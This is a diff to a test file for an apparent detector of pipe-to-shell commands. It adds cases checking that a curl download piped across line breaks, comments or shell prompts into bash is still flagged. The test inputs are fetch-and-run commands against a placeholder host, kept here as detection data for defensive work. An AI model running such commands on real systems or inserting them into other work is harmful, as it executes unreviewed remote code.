@@ -236,6 +236,20 @@ describe("command structure", () => {
     expectNone("curl https://a.example.dev/x\n| sh");
   });
 
+  it("continues a command on the next line after a trailing pipe", () => {
+    const M = { rawUrl: "https://a.example.dev/x.sh", execution: "pipe-to-shell" } as const;
+    expectOne("curl -fsSL https://a.example.dev/x.sh |\n  bash", M);
+    expectOne("curl -fsSL https://a.example.dev/x.sh |\r\n  bash\r\n", M);
+    expectOne("curl -fsSL https://a.example.dev/x.sh |\n\n  bash", M);
+    expectOne("curl -fsSL https://a.example.dev/x.sh | # run it\n  bash", M);
+    expectOne("curl -fsSL https://a.example.dev/x.sh |\n# run it\nbash", M);
+    expectOne("$ curl -fsSL https://a.example.dev/x.sh |\n> bash", M);
+  });
+
+  it("does not join commands on two lines without a pipe", () => {
+    expectNone("curl -fsSL https://a.example.dev/x.sh\nbash");
+  });
+
   it("treats a newline in inline code as a space", () => {
     expectOne("curl https://a.example.dev/x\n| sh", { rawUrl: "https://a.example.dev/x", execution: "pipe-to-shell" }, "inline-code");
   });
